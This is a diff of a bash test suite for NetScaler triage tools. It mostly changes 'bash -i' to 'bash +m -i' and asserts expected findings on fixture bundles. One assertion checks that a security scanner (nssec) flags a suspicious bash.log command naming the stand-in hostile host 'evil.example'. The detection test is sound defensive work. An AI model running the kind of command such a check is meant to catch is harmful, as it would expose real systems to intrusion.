+    out_v6=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$Q_ADC' && nsips -w vs_v6" </dev/null 2>&1)
     if echo "$out_qips" | grep -q "Prod Portal VIP (SSL) -> 10.50.3.50:443" && echo "$out_qips" | grep -q "Web Server 01 (10.20.1.10:80)"; then
         echo "[PASS] [V31-NSIPS-QUOTED] nsips cleanly parsed & traced quoted VIP/Service/Server with spaces."
         PASS=$((PASS + 1))
@@ -867,7 +869,7 @@ EOF
         echo "2026-11-$dd 10:00:00 INFO old" > "$C_REAL/var/mps/log/cve_upgrade.log.2026-11-${dd}_10-00"
     done
 
-    out_creal_lic=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$C_REAL' && mpslic" </dev/null 2>&1)
+    out_creal_lic=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$C_REAL' && mpslic" </dev/null 2>&1)
     if echo "$out_creal_lic" | grep -q "ns-vpx" && echo "$out_creal_lic" | grep -q "ACTIVE" && echo "$out_creal_lic" | grep -q "2026-12-18" && ! echo "$out_creal_lic" | grep -q "EYJ_SECRET_JWT_BLOB"; then
         echo "[PASS] [V31-CSV-EPOCH] mpslic aligned quoted-comma las_license_device.csv cleanly & formatted token_exp (2026-12-18)."
         PASS=$((PASS + 1))
@@ -876,7 +878,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_creal_deep=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$TMP_BASE/101980004/NetScalerConsole' && nsdeep -q" </dev/null 2>&1)
+    out_creal_deep=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$TMP_BASE/101980004/NetScalerConsole' && nsdeep -q" </dev/null 2>&1)
     c_log04=$(find "$TMP_BASE/101980004/101980004_triage" -name "*_04_recent_logs.txt" 2>/dev/null | head -n 1)
     if [ -s "$c_log04" ] && grep -q "remaining connection slots" "$c_log04" && grep -q "407 Proxy" "$c_log04" && grep -q "netscalermas.cloud.com" "$c_log04" && grep -q "lstreamd drop hit" "$c_log04" && grep -q "ACTIVE_CVE_UPGRADE_HIT" "$c_log04" && echo "$out_creal_deep" | grep -q "WinSCP folder: $TMP_BASE/101980004/101980004_triage"; then
         echo "[PASS] [V31-CON-REAL-LOGS-WRAP] All 5 real Console log names + active cve_upgrade.log captured & wrapper printed exact <CASE>_triage path."
@@ -892,8 +894,8 @@ EOF
     printf "#NS14.1 Build 66.62\nset ssl vserver vs1 -tls12 ENABLED\n" > "$U_DIR/nsconfig/ns.conf"
     printf "#NS14.1 Build 66.62\nset ssl vserver vs1 -tls12 DISABLED -ssl3 ENABLED\n" > "$U_DIR/shell/ns_running_config.conf"
     printf "exec: show ns info\n    Last Config Changed Time: Fri Dec 25 10:05:00 IST 2026\n    Last Config Saved Time: Fri Dec 25 09:00:00 IST 2026\n" > "$U_DIR/shell/showcmds.txt"
-    out_udiff=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$U_DIR' && nsdiff -f" </dev/null 2>&1)
-    out_2dir=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; nsdiff '$Q_ADC' '$U_DIR'" </dev/null 2>&1)
+    out_udiff=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$U_DIR' && nsdiff -f" </dev/null 2>&1)
+    out_2dir=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; nsdiff '$Q_ADC' '$U_DIR'" </dev/null 2>&1)
     if echo "$out_udiff" | grep -q "\-tls12 DISABLED -ssl3 ENABLED" && echo "$out_2dir" | grep -q "Prod Portal VIP"; then
         echo "[PASS] [V31-NSDIFF-PARAM-2DIR] nsdiff -f revealed unsaved param change (Saved < Changed) & nsdiff <dirA> <dirB> worked."
         PASS=$((PASS + 1))
@@ -916,7 +918,7 @@ exec: show ssl certKey
    Status: Expired, Days to expiration: -200
 Done
 EOF
-    out_ssep=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$S_DIR' && nstriage -q" </dev/null 2>&1)
+    out_ssep=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$S_DIR' && nstriage -q" </dev/null 2>&1)
     if ! echo "$out_ssep" | grep -q "vs_dis_sep" && echo "$out_ssep" | grep -q "\[WARNING\].*Unused expired SSL" && ! echo "$out_ssep" | grep -q "\[CRITICAL\].*Expired SSL"; then
         echo "[PASS] [V31-SSL-DIS-UNUSED] Separate 'disable vserver' honored & unused expired cert downgraded to [WARNING]."
         PASS=$((PASS + 1))
@@ -964,9 +966,9 @@ EOF
         openssl genrsa -out "$BK_FULL/nsconfig/ssl/other.key" 2048 >/dev/null 2>&1
     fi
 
-    t_bf=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_FULL'" </dev/null 2>/dev/null | tail -n 1)
-    t_bb=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_BASIC'" </dev/null 2>/dev/null | tail -n 1)
-    t_nc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_CASE/standalone_ns.conf'" </dev/null 2>/dev/null | tail -n 1)
+    t_bf=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_FULL'" </dev/null 2>/dev/null | tail -n 1)
+    t_bb=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_BASIC'" </dev/null 2>/dev/null | tail -n 1)
+    t_nc=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$BK_CASE/standalone_ns.conf'" </dev/null 2>/dev/null | tail -n 1)
     if [ "$t_bf" = "BACKUP_FULL" ] && [ "$t_bb" = "BACKUP_BASIC" ] && [ "$t_nc" = "NSCONF" ]; then
         echo "[PASS] [V31-8WAY-DETECT] Cleanly detected BACKUP_FULL, BACKUP_BASIC & standalone NSCONF."
         PASS=$((PASS + 1))
@@ -975,7 +977,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_aud=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_FULL' && nsaudit" </dev/null 2>&1)
+    out_aud=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_FULL' && nsaudit" </dev/null 2>&1)
     if echo "$out_aud" | grep -q "classic policy" && echo "$out_aud" | grep -q "Legacy .lic" && echo "$out_aud" | grep -q "SNICert ONLY" && echo "$out_aud" | grep -q "Plaintext LDAP" && echo "$out_aud" | grep -q "missing -relaystateRule" && echo "$out_aud" | grep -q "STAYSECONDARY" && echo "$out_aud" | grep -q "router bgp 65001" && echo "$out_aud" | grep -q "Restore Keys.*Present=\[\.F1\.key"; then
         echo "[PASS] [V31-NSAUDIT] nsaudit caught classic policies, .lic blocker, SNI-no-default, plaintext LDAP, SAML, STAYSECONDARY, ZebOS & restore keys."
         PASS=$((PASS + 1))
@@ -985,7 +987,7 @@ EOF
     fi
 
     if command -v openssl >/dev/null 2>&1; then
-        out_offssl=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_FULL' && nscerts" </dev/null 2>&1)
+        out_offssl=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_FULL' && nscerts" </dev/null 2>&1)
         if echo "$out_offssl" | grep -q "OFFLINE openssl audit" && echo "$out_offssl" | grep -q "\[KEY MISMATCH!\]" && echo "$out_offssl" | grep -q "portal.example.com"; then
             echo "[PASS] [V31-OFFLINE-SSL] Offline openssl nscerts verified valid cert & caught cert-to-key mismatch on BACKUP_FULL."
             PASS=$((PASS + 1))
@@ -995,7 +997,7 @@ EOF
         fi
     fi
 
-    out_bkdeep=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_CASE' && nsdeep -a -q" </dev/null 2>&1)
+    out_bkdeep=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$BK_CASE' && nsdeep -a -q" </dev/null 2>&1)
     bf_05=$(find "$BK_CASE/101980007_triage" -name "*BackupFull*05_config_diff.txt" 2>/dev/null | head -n 1)
     bf_02=$(find "$BK_CASE/101980007_triage" -name "*BackupFull*02_show_triage.txt" 2>/dev/null | head -n 1)
     nc_03=$(find "$BK_CASE/101980007_triage" -name "*Conf*03_system_inventory.txt" 2>/dev/null | head -n 1)
@@ -1106,7 +1108,7 @@ EOF
     fi
 
     # Assert 46: nsgw -s on GW_BAD catches STA DOWN, nextHopServer, unlinked cert, SAML, STA/ICA/503 logs, saves clean 07 report
-    out_gw_bad=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BAD' && nsgw -s" </dev/null 2>&1)
+    out_gw_bad=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BAD' && nsgw -s" </dev/null 2>&1)
     gw_rpt="$GW_CASE/101980099_triage/P-10.70.1.10-27Dec2026_12_00/101980099_P-10.70.1.10-27Dec2026_12_00_07_gw_cvad_report.txt"
     if [ -s "$gw_rpt" ] && grep -q "Citrix Gateway Prod" "$gw_rpt" && grep -q "1 STA Server(s) marked DOWN" "$gw_rpt" && grep -q "nextHopServer" "$gw_rpt" && grep -q "STA ticket validation failed" "$gw_rpt" && grep -q "503 Service Unavailable" "$gw_rpt" && grep -q "ICA/VDA/EDT Failure Lines: 1" "$gw_rpt" && grep -q "10.70.1.11" "$gw_rpt" && grep -q "Citrix Delivery Services" "$gw_rpt" && ! grep -q $'\033\[' "$gw_rpt"; then
         echo "[PASS] [V32-GW-FULL] nsgw -s generated ANSI-clean 07_gw_cvad_report.txt with STA DOWN, nextHopServer, cert/SAML/log evidence & CVAD handoff note."
@@ -1117,7 +1119,7 @@ EOF
     fi
 
     # Assert 47: nscvad alias on clean Gateway bundle reports NETSCALER GATEWAY SIDE: CLEAN + CVAD boundary guidance
-    out_gw_ok=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nscvad alice" </dev/null 2>&1)
+    out_gw_ok=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nscvad alice" </dev/null 2>&1)
     if echo "$out_gw_ok" | grep -q "NETSCALER GATEWAY SIDE: CLEAN" && echo "$out_gw_ok" | grep -q "Successes: 1 | Failures: 0" && echo "$out_gw_ok" | grep -q "ip.addr == 10.70.1.21"; then
         echo "[PASS] [V32-GW-CLEAN-ALIAS] nscvad alias on healthy Gateway printed CLEAN NetScaler side + pre-filled SNIP Wireshark filter."
         PASS=$((PASS + 1))
@@ -1128,7 +1130,7 @@ EOF
 
     # Assert 48: nsgw on BACKUP_FULL runs offline openssl check and catches Gateway cert/key mismatch
     if command -v openssl >/dev/null 2>&1; then
-        out_gw_bk=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BK' && nsgw" </dev/null 2>&1)
+        out_gw_bk=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BK' && nsgw" </dev/null 2>&1)
         if echo "$out_gw_bk" | grep -q "\[KEY MISMATCH!\]" && echo "$out_gw_bk" | grep -q "Cert/key mismatch on 'gw_badkey'"; then
             echo "[PASS] [V32-GW-BACKUP-SSL] nsgw caught Gateway cert-to-key mismatch via offline openssl on BACKUP_FULL."
             PASS=$((PASS + 1))
@@ -1139,7 +1141,7 @@ EOF
     fi
 
     # Assert 49: nsdeep -q on GW_OK auto-generates 07_gw_cvad_report.txt + includes nsgw in 03_system_inventory.txt, and skips 07 on non-GW bundle!
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nsdeep -q" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nsdeep -q" </dev/null >/dev/null 2>&1
     gw_ok_07="$GW_CASE/101980099_triage/P-10.70.1.20-27Dec2026_12_00/101980099_P-10.70.1.20-27Dec2026_12_00_07_gw_cvad_report.txt"
     gw_ok_03="$GW_CASE/101980099_triage/P-10.70.1.20-27Dec2026_12_00/101980099_P-10.70.1.20-27Dec2026_12_00_03_system_inventory.txt"
     nongw_07=$(find "$CASE_DIR/101999999_triage" -name "*07_gw_cvad_report.txt" 2>/dev/null | head -n 1)
@@ -1152,8 +1154,8 @@ EOF
     fi
 
     # Assert 50: Zero leaked inner helper _nsgw_render + nstriage flags STA DOWN on Gateway bundle
-    out_gw_tri=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BAD' && nstriage -q" </dev/null 2>&1)
-    gw_leak=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nsgw >/dev/null; type _nsgw_render >/dev/null 2>&1 && echo _nsgw_render" </dev/null 2>/dev/null)
+    out_gw_tri=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_BAD' && nstriage -q" </dev/null 2>&1)
+    gw_leak=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$GW_OK' && nsgw >/dev/null; type _nsgw_render >/dev/null 2>&1 && echo _nsgw_render" </dev/null 2>/dev/null)
     if echo "$out_gw_tri" | grep -q "1 Gateway STA Server(s) marked DOWN" && [ -z "$gw_leak" ]; then
         echo "[PASS] [V32-GW-TRIAGE-NOLEAK] nstriage flagged live STA DOWN in scorecard & zero _nsgw_render helper leaked."
         PASS=$((PASS + 1))
@@ -1202,7 +1204,7 @@ EOF
     echo "<report><status>ACTIVE</status></report>" > "$NS14_ADC/nsconfig/license/xml/report.xml"
 
     # Assert 51: nsgslb parses ns.conf + showcmds.txt GSLB site MEP DOWN & syncStatus
-    out_gslb=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsgslb" </dev/null 2>&1)
+    out_gslb=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsgslb" </dev/null 2>&1)
     if echo "$out_gslb" | grep -q "Site_EU" && echo "$out_gslb" | grep -q "MEP connection failed" && echo "$out_gslb" | grep -q "RPC auth mismatch"; then
         echo "[PASS] [V33-GSLB-BUNDLE] nsgslb parsed ns.conf GSLB sites & showcmds.txt MEP DOWN + syncStatus."
         PASS=$((PASS + 1))
@@ -1212,7 +1214,7 @@ EOF
     fi
 
     # Assert 52: nssec catches suspicious bash.log shell cmd + signedexe.log violation
-    out_sec14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nssec" </dev/null 2>&1)
+    out_sec14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nssec" </dev/null 2>&1)
     if echo "$out_sec14" | grep -q "SUSPICIOUS SHELL CMDS" && echo "$out_sec14" | grep -q "evil.example" && echo "$out_sec14" | grep -q "SIGNED-EXE INTEGRITY ALERT"; then
         echo "[PASS] [V33-SEC-BASH-SE] nssec caught suspicious bash.log command & signedexe.log integrity alert."
         PASS=$((PASS + 1))
@@ -1222,7 +1224,7 @@ EOF
     fi
 
     # Assert 53: mpstelem on ADC reads admparam.conf + var/mastools/logs/ proxy 407
-    out_mt14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && mpstelem" </dev/null 2>&1)
+    out_mt14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && mpstelem" </dev/null 2>&1)
     if echo "$out_mt14" | grep -q "adm_ip=10.74.1.40" && echo "$out_mt14" | grep -q "HTTP 407 Proxy Authentication Required"; then
         echo "[PASS] [V33-MASTOOLS-LOG] mpstelem parsed admparam.conf & var/mastools/logs/ proxy 407 error."
         PASS=$((PASS + 1))
@@ -1232,8 +1234,8 @@ EOF
     fi
 
     # Assert 54: nsnotice surfaces nsumond.log & nsgw surfaces vpndebug.log + portaltheme.log
-    out_not14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsnotice" </dev/null 2>&1)
-    out_gw14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsgw" </dev/null 2>&1)
+    out_not14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsnotice" </dev/null 2>&1)
+    out_gw14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nsgw" </dev/null 2>&1)
     if echo "$out_not14" | grep -q "nssf.pl probe failed" && echo "$out_gw14" | grep -q "STA ticket error invalid response" && echo "$out_gw14" | grep -q "RfWebUI_Corp"; then
         echo "[PASS] [V33-UMON-VPNDBG] nsnotice surfaced nsumond.log & nsgw surfaced vpndebug.log + portaltheme.log."
         PASS=$((PASS + 1))
@@ -1243,7 +1245,7 @@ EOF
     fi
 
     # Assert 55: nstriage flags signedexe.log, nsumond.log & showcmds.txt GSLB MEP DOWN (real bundle sources only!)
-    out_tri14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nstriage -q" </dev/null 2>&1)
+    out_tri14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nstriage -q" </dev/null 2>&1)
     if echo "$out_tri14" | grep -q "Signed-executable integrity violation" && echo "$out_tri14" | grep -q "GSLB remote site / MEP marked DOWN" && echo "$out_tri14" | grep -q "Custom monitor (nsumond) errors"; then
         echo "[PASS] [V33-TRIAGE-BUNDLE] nstriage flagged signedexe, nsumond & showcmds GSLB MEP DOWN cleanly."
         PASS=$((PASS + 1))
@@ -1253,8 +1255,8 @@ EOF
     fi
 
     # Assert 56: lcsh includes verified 14.1 live-only tools (check vpn vserver, /tmp/nskrb.debug, drill, Cloud VPX, FIPS warning) & nslic reads report.xml
-    out_lcsh=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh" </dev/null 2>&1)
-    out_lic14=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nslic" </dev/null 2>&1)
+    out_lcsh=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh" </dev/null 2>&1)
+    out_lic14=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NS14_ADC' && nslic" </dev/null 2>&1)
     if echo "$out_lcsh" | grep -q "check vpn vserver" && echo "$out_lcsh" | grep -q "/tmp/nskrb.debug" && echo "$out_lcsh" | grep -q "drill <fqdn>" && echo "$out_lcsh" | grep -q "CTX209146" && echo "$out_lcsh" | grep -q "Cloud VPX" && echo "$out_lic14" | grep -q "ACTIVE"; then
         echo "[PASS] [V33-LCSH-LIC] lcsh has verified 14.1 live-only CLI/pipes/drill/Cloud-VPX/FIPS safety & nslic reads xml/report.xml."
         PASS=$((PASS + 1))
@@ -1318,7 +1320,7 @@ bind lb vserver vs_tenant svc_ten
 EOF
 
     # Assert 57: nsips -a vs_billing
-    out_mc_ips=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsips -a vs_billing" </dev/null 2>&1)
+    out_mc_ips=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsips -a vs_billing" </dev/null 2>&1)
     if echo "$out_mc_ips" | grep -q "10.80.2.20:8080" && echo "$out_mc_ips" | grep -q "10.80.2.10:80" && echo "$out_mc_ips" | grep -q "IDENTICAL to nsconfig/ns.conf" && echo "$out_mc_ips" | grep -q "DIFFERS from nsconfig/ns.conf" && echo "$out_mc_ips" | grep -q "PART:TenantA"; then
         echo "[PASS] [V34-MC-NSIPS] nsips -a compared Saved vs .0 (collapsed), pre-upgrade NS13.1 (differs) & TenantA partition."
         PASS=$((PASS + 1))
@@ -1328,8 +1330,8 @@ EOF
     fi
 
     # Assert 58: nslist -a vs_billing + nslist -c <file>
-    out_mc_list=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nslist -a vs_billing" </dev/null 2>&1)
-    out_mc_lc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nslist -c '$MC_ADC/nsconfig/ns.conf.NS13.1-53.24' vs_billing" </dev/null 2>&1)
+    out_mc_list=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nslist -a vs_billing" </dev/null 2>&1)
+    out_mc_lc=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nslist -c '$MC_ADC/nsconfig/ns.conf.NS13.1-53.24' vs_billing" </dev/null 2>&1)
     if echo "$out_mc_list" | grep -q "ck_prod_2026" && echo "$out_mc_list" | grep -q "ck_prod_2025" && echo "$out_mc_lc" | grep -q "ck_prod_2025" && ! echo "$out_mc_lc" | grep -q "ck_prod_2026"; then
         echo "[PASS] [V34-MC-NSLIST] nslist -a and nslist -c cleanly compared SSL/member bindings across configs."
         PASS=$((PASS + 1))
@@ -1339,8 +1341,8 @@ EOF
     fi
 
     # Assert 59: nscerts -a and nscerts -A
-    out_mc_certs=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nscerts -a" </dev/null 2>&1)
-    out_mc_certsA=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nscerts -A" </dev/null 2>&1)
+    out_mc_certs=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nscerts -a" </dev/null 2>&1)
+    out_mc_certsA=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nscerts -A" </dev/null 2>&1)
     if echo "$out_mc_certs" | grep -q "prod2026.crt" && echo "$out_mc_certs" | grep -q "prod2025.crt" && echo "$out_mc_certs" | grep -q "ck_prod_2026 -> ck_inter" && echo "$out_mc_certsA" | grep -q "printed because -A was used"; then
         echo "[PASS] [V34-MC-NSCERTS] nscerts -a showed certKey/chain/binding evolution & -A printed full uncollapsed output."
         PASS=$((PASS + 1))
@@ -1350,9 +1352,9 @@ EOF
     fi
 
     # Assert 60: nsgslb -a, nsaudit -a --upgrade & nsgw -a
-    out_mc_gslb=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsgslb -a" </dev/null 2>&1)
-    out_mc_aud=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsaudit -a --upgrade" </dev/null 2>&1)
-    out_mc_gw=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsgw -a" </dev/null 2>&1)
+    out_mc_gslb=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsgslb -a" </dev/null 2>&1)
+    out_mc_aud=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsaudit -a --upgrade" </dev/null 2>&1)
+    out_mc_gw=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$MC_ADC' && nsgw -a" </dev/null 2>&1)
     if echo "$out_mc_gslb" | grep -q "Site_EU" && echo "$out_mc_gslb" | grep -q "DIFFERS from" && echo "$out_mc_aud" | grep -q "classic policy" && echo "$out_mc_gw" | grep -q "ddc-new.corp.local" && echo "$out_mc_gw" | grep -q "ddc-old.corp.local"; then
         echo "[PASS] [V34-MC-GSLB-AUD-GW] nsgslb -a, nsaudit -a --upgrade & nsgw -a caught all historical config differences."
         PASS=$((PASS + 1))
@@ -1362,9 +1364,9 @@ EOF
     fi
 
     # Assert 61: lcsh ports & lcsh qol + zero leaked helpers
-    out_lp=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh ports" </dev/null 2>&1)
-    out_lq=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh qol" </dev/null 2>&1)
-    lc_leak=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh ports >/dev/null; type _lcsh_ports >/dev/null 2>&1 && echo _lcsh_ports" </dev/null 2>/dev/null)
+    out_lp=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh ports" </dev/null 2>&1)
+    out_lq=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh qol" </dev/null 2>&1)
+    lc_leak=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; lcsh ports >/dev/null; type _lcsh_ports >/dev/null 2>&1 && echo _lcsh_ports" </dev/null 2>/dev/null)
     if echo "$out_lp" | grep -q "UDP 3003" && echo "$out_lp" | grep -q "telnet://<IP>:<PORT>" && echo "$out_lp" | grep -q "nstcpdump.sh" && echo "$out_lp" | grep -q "show ns acl" && echo "$out_lq" | grep -q "show ns runningConfig" && echo "$out_lq" | grep -q "drill <fqdn>" && [ -z "$lc_leak" ]; then
         echo "[PASS] [V34-LCSH-TOPICS] lcsh ports & lcsh qol verified (port matrix, curl telnet://, nstcpdump.sh, ACLs, QoL, zero leaks)."
         PASS=$((PASS + 1))
@@ -1419,10 +1421,10 @@ exec: show ns laslicense
  Done
 EOF
 
-    out_fhw=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$FIPS_HW' && sysinfo" </dev/null 2>&1)
-    out_fsw=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$FIPS_SW' && sysinfo" </dev/null 2>&1)
-    out_fnf=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NON_FIPS' && sysinfo" </dev/null 2>&1)
-    out_nlas=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NON_FIPS' && nslic" </dev/null 2>&1)
+    out_fhw=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$FIPS_HW' && sysinfo" </dev/null 2>&1)
+    out_fsw=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$FIPS_SW' && sysinfo" </dev/null 2>&1)
+    out_fnf=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NON_FIPS' && sysinfo" </dev/null 2>&1)
+    out_nlas=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NON_FIPS' && nslic" </dev/null 2>&1)
     if echo "$out_fhw" | grep -q "YES -- Hardware HSM (NITROX-III) \[Label: ProdHSM01\]" && echo "$out_fhw" | grep -q "CTX209146" && echo "$out_fsw" | grep -q "Software/Platform FIPS Mode ACTIVE" && echo "$out_fnf" | grep -q "\[FIPS / HSM\] : No (Standard non-FIPS appliance)" && echo "$out_nlas" | grep -q "show ns laslicense" && echo "$out_nlas" | grep -q "Status:  INACTIVE"; then
         echo "[PASS] [V34-FIPS-AND-LAS] sysinfo caught HW HSM & SW FIPS, had zero false positives on real VPX-on-SDX & nslic read show ns laslicense."
